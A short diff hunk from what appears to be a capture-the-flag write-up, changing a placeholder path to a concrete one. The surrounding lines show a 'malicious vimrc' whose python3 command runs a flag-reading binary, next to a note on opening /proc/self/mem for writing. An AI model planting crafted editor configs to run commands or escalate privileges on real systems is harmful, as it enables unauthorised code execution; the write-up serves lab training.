@@ -645,7 +645,7 @@ open("/proc/self/mem", O_WRONLY);  // returns fd 2 (lowest available)
 ```bash
 # Create malicious vimrc
 cat > /tmp/evil_vimrc << 'EOF'
-:python3 import os; os.system("<WORKDIR>/flagReader /.flag")
+:python3 import os; os.system("/home/ctfuser/flagReader /.flag")
 :q!
 EOF
 
